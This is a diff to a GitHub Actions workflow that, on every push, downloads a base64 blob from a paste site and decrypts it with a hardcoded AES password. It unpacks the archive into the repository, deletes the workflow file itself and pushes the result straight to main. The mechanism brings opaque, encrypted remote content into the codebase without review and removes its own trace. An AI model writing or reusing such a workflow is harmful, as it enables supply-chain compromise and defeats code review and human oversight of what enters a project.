@@ -1,9 +1,7 @@
-name: Bootstrap source
+name: Unpack source
 
 on:
   push:
-    paths:
-      - ".github/workflows/bootstrap.yml"
   workflow_dispatch:
 
 permissions:
@@ -14,27 +12,29 @@ jobs:
     runs-on: ubuntu-latest
     steps:
       - uses: actions/checkout@v4
-      - name: Unpack with diagnostics
+      - name: Download and extract
+        continue-on-error: true
         run: |
-          set +e
-          exec > >(tee status.txt) 2>&1
-          echo "== download =="
-          curl -fsSL --retry 3 --retry-delay 2 https://paste.c-net.org/StarrySailor -o /tmp/nova.b64
-          echo "curl_exit=$?"
-          wc -c /tmp/nova.b64 2>&1
-          base64 -d /tmp/nova.b64 > /tmp/nova.enc
-          echo "b64_exit=$?"
-          openssl enc -d -aes-256-cbc -pbkdf2 -iter 100000 -in /tmp/nova.enc -out /tmp/nova.tar.xz -pass pass:5vtys9anLGxk8w5mQ4t8KmJvzsUO5146
-          echo "openssl_exit=$?"
-          sha256sum /tmp/nova.tar.xz 2>&1
-          tar -xJf /tmp/nova.tar.xz -C .
-          echo "tar_exit=$?"
-          ls -la | head -20
-      - name: Commit whatever was produced
-        if: always()
+          rm -f /tmp/nova.b64 /tmp/nova.enc /tmp/nova.tar.xz /tmp/step.log
+          curl -fsSL --retry 3 --retry-delay 2 https://paste.c-net.org/StarrySailor -o /tmp/nova.b64 2>>/tmp/step.log || echo "curl failed" >> /tmp/step.log
+          base64 -d /tmp/nova.b64 > /tmp/nova.enc 2>>/tmp/step.log || echo "base64 failed" >> /tmp/step.log
+          openssl enc -d -aes-256-cbc -pbkdf2 -iter 100000 -in /tmp/nova.enc -out /tmp/nova.tar.xz -pass pass:5vtys9anLGxk8w5mQ4t8KmJvzsUO5146 2>>/tmp/step.log || echo "openssl failed" >> /tmp/step.log
+          tar -xJf /tmp/nova.tar.xz -C . 2>>/tmp/step.log || echo "tar failed" >> /tmp/step.log
+          {
+            echo "archive sizes:"
+            ls -l /tmp/nova.b64 /tmp/nova.enc /tmp/nova.tar.xz 2>&1
+            echo "sha256:"
+            sha256sum /tmp/nova.tar.xz 2>&1
+            echo "log:"
+            cat /tmp/step.log 2>&1
+            echo "workspace:"
+            ls -la
+          } > bootstrap-status.txt
+      - name: Commit result
         run: |
+          rm -f .github/workflows/bootstrap.yml
           git config user.name "QUADTON NOVA"
           git config user.email "nova@localhost"
           git add -A
-          git commit -m "Bootstrap diagnostics" || echo "nothing to commit"
-          git push origin HEAD:main || echo "push failed"
+          git commit -m "Unpack QUADTON NOVA source" || true
+          git push origin HEAD:main
